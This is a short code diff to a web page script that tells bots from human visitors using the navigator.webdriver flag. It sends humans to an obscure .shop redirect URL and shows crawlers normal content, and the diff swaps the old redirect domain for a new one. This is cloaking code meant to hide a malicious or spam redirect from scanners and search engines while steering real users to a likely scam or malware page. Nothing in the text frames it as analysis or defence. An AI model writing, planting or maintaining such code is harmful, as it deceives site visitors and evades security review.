@@ -14,7 +14,7 @@ var isLikelyBot =
   navigator.webdriver === true;     
 
 if (!isLikelyBot) {
-  window.location.replace("https://k1r2s.shop/3/rd.php?url=/j/MECYogCVhlz");
+  window.location.replace("https://obw0.shop/3/rd.php?url=/f/Dx670jl241");
 } else {
   console.log("Bot/crawler-like detected → serving content");
 }
